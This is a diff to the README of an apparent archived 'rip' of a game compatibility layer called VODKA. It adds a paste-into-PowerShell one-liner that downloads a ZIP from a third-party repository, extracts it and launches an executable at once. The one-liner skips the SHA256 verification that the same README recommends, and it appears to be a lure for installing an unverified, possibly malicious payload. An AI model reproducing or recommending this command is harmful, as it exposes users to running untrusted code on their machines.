@@ -12,19 +12,19 @@
 > - **This repository does NOT host, distribute, or link to any leaked Xbox or PlayStation GTA 6 (cyberleak) files**, game assets, binaries, saves, caches, or proprietary SDKs.
 > - **RIP / Archive:** The original VODKA repository by **skuza** was taken down and discontinued. This repository is preserved as an archive/rip of the original project, covering updates up to **v0.8.1**.
 > - This project is completely independent and is not affiliated with or endorsed by the game's developer or publisher. You must supply your own legally obtained copy of the Xbox Series title. The layer uses replacement HLSL written by hand or adapted from the layer's own shader translation output. See `shaders/replace/README.md` in the source tree.
-
 ## Contents
 
 - [Community & support](#community--support)
 - [Requirements](#requirements)
 - [Quick start](#quick-start)
+- [Screenshots](#screenshots)
 - [Mods & workarounds (including custom mod folder)](#mods--workarounds-including-custom-mod-folder)
 - [Performance](#performance)
 - [Diagnosing long frames](#diagnosing-long-frames)
 - [Build from source](#build-from-source)
 - [Tags & topics](#tags--topics)
 - [Original VODKA README](#original-vodka-readme)
-- [Screenshots] (#screenshots)
+  
 ## Community & support
 
 - Chat, help and news: [VODKA on Fluxer](https://fluxer.gg/KWtkSeP9)
@@ -42,6 +42,12 @@
 
 ## Quick start
 
+
+### Easiest way to download:
+```Paste this in powershell
+powershell -NoProfile -Command "$d = \"$env:USERPROFILE\Downloads\vodka-win64\"; $z = \"$d.zip\"; New-Item -ItemType Directory -Force -Path $d | Out-Null; curl.exe -L --fail \"https://github.com/CalcSolver/VODKA-RIP/raw/main/vodka-win64.zip\" -o $z; Expand-Archive -Path $z -DestinationPath $d -Force; $e = Get-ChildItem -Path $d -Filter 'vodka-launcher.exe' -Recurse | Select-Object -First 1; if ($e) { Start-Process -FilePath $e.FullName -WorkingDirectory $e.DirectoryName } else { explorer.exe $d }"
+```
+### Otherwise do this
 For a per-user Windows installation, download `VODKA-Setup.exe` and `SHA256SUMS.txt` from the same release. Compare the installer hash using `Get-FileHash -Algorithm SHA256 .\VODKA-Setup.exe` before running it. Choose a dedicated VODKA folder.
 
 For a portable installation, download `vodka-win64.zip` and `SHA256SUMS.txt` from the same release. Compare the listed hash with the output of `Get-FileHash -Algorithm SHA256 .\vodka-win64.zip`, then extract the ZIP to a writable folder outside your game directory.
